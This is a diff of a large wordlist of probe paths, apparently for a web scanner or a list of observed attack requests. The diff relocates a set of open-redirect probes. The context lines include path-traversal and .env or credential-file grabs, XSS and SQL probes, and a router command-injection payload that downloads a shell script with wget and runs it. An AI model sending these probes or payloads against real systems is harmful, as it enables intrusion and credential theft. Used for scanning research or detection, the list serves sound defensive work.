@@ -2487,6 +2487,7 @@ $(pwd)/.env.staging
 ?path=../../../../../../var/www/html/wp-config.php
 ?pp=enable&pp=env
 ?pp=env&pp=env
+?redirect=http://testdomain.com
 ?rest_route=/pm/v2/projects/1/update
 ?target=/config/.env
 ?target=/var/www/html/.env
@@ -2497,6 +2498,7 @@ $(pwd)/.env.staging
 ?url=/home/user/.env
 ?url=/var/www/.env
 ?url=file:/var/www/html/.env
+?url=http://testdomain.com
 @fs/app/.env?raw??
 @fs/root/.env?raw??
 ADMIN/.env
@@ -2964,6 +2966,7 @@ assets/pubspec.yaml
 auth/admin/main/console/config
 auth/admin/master/console/config
 auth/auth.json
+auth?url=http://testdomain.com
 authentication/auth.json
 aws-bedrock.config
 aws-bedrock.env
@@ -3562,6 +3565,7 @@ global.asax
 glpi/status.php
 glpi2/status.php
 go.sum
+go?url=http://testdomain.com
 goform/fast_setting_wifi_set
 goform/setUsbUnload
 google-ai.yml
@@ -3850,6 +3854,7 @@ nbproject/project.properties
 nest/.env
 netlify/.env
 news-app/.env
+next?next=http://testdomain.com
 nginx_status
 niffler-frontend/.env
 nmaplowercheck1795228276
@@ -3899,6 +3904,7 @@ ops/vagrant/.env
 option/.env
 order/%252eenv
 order/.env
+out.php?url=http://testdomain.com
 out/.env
 outputs/.env
 ovh-backups.json
@@ -4072,6 +4078,7 @@ qa/config.env
 query
 question2/.env
 qv-frontend/.env
+r?url=http://testdomain.com
 rEaCt/.EnV
 rabbitmq-cluster/.env
 radio/application/configs/application.ini
@@ -4084,6 +4091,13 @@ react/.env.jpg
 react_todo/.env
 readme.txt
 recentservers.xml
+redirect-to?url=http://testdomain.com
+redirect.php?goto=http://testdomain.com
+redirect.php?u=http://testdomain.com
+redirect.php?url=http://testdomain.com
+redirect///testdomain.com
+redirect/?url=http://testdomain.com
+redirect?url=http://testdomain.com
 redmine/config/configuration.yml
 redmine/config/environment.rb
 redmine/config/initializers/secret_token.rb
@@ -4457,6 +4471,7 @@ update.sh
 upfiles/.env
 upload.sh
 uploads/auth.json
+url?url=//testdomain.com
 user.ini
 user/.env.bak
 user/.env.dev
@@ -5153,14 +5168,12 @@ zmusic-frontend/.env
 ?query=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 ?query=SELECT%20version%28%29
 ?redirect=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
-?redirect=http://testdomain.com
 ?ref=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 ?rest_route=/age-gate/v3/check
 ?rest_route=/age-gate/v3/check&age_gate[lang]=../../../../../../../../wp-config
 ?s=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 ?search=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 ?url=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
-?url=http://testdomain.com
 @fs/..%252f..%252f..%252f..%252f..%252fproc/self/environ?raw??
 @fs/..%252f..%252f..%252f..%252f..%252froot/.env?raw??
 @fs/..%2f..%2f..%2f..%2f..%2fapp/.env?raw??
@@ -5495,7 +5508,6 @@ attachments.zip
 auth/.env?v=Xq4xJ
 auth/signin
 auth/v1/health
-auth?url=http://testdomain.com
 authpoint/
 awcuser/cgi-bin/vcs?xml=noXsl
 awcuser/cgi-bin/vcs?xml=withXsl&xsl=/vcs/vcs_home.xsl
@@ -5979,7 +5991,6 @@ global-protect/getconfig.esp
 global-protect/prelogin.esp?tmp=tmp&clientVer=4100&clientos=Windows
 global/.env
 globals.php
-go?url=http://testdomain.com
 goautodial-agent/astguiclient.php
 goautodial/
 goform/WriteFacMac
@@ -6321,7 +6332,6 @@ new/.env?v=18e62112552c9c3d
 news/wp-includes/wlwmanifest.xml
 nexmo.env
 next.config.js?v=18e6211ff79ba162
-next?next=http://testdomain.com
 nextjs.zip
 ng/
 nginx/.env?v=18e621126ef2c14a
@@ -6420,7 +6430,6 @@ opensearch.xml
 opt/app/.env
 order/.env?v=9JYfS
 orders/.env
-out.php?url=http://testdomain.com
 output/.env
 ows?service=WFS&request=GetCapabilities
 p91qzvtg54713g
@@ -6529,7 +6538,6 @@ query?q=SHOW+DIAGNOSTICS
 queues/.env
 quote/
 r09pfxa2iztjq3
-r?url=http://testdomain.com
 rails.zip
 rails/info/routes
 railway.json?v=18e6211e43f3c946
@@ -6540,13 +6548,6 @@ react.zip
 reconx-cf19e009375d
 recordings/
 redfish/v1
-redirect-to?url=http://testdomain.com
-redirect.php?goto=http://testdomain.com
-redirect.php?u=http://testdomain.com
-redirect.php?url=http://testdomain.com
-redirect///testdomain.com
-redirect/?url=http://testdomain.com
-redirect?url=http://testdomain.com
 redis
 redis/.env
 redis/info
@@ -6881,7 +6882,6 @@ uploads/%2eenv?v=enDsu
 uploads/backup.tar.gz
 uploads/backup.zip
 upnp/control/basicevent1
-url?url=//testdomain.com
 user.cgi
 user.cgi?NDDNS_ENABLE=1&DDNS_WILDCARD=1&DDNS_BACKUP_MX=0&SERVICE=ddns&DDNS_PROVIDER=0&DDNS_TYPE=0&DDNS_HOST=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}arris;`
 user/%2eenv?v=g13dF
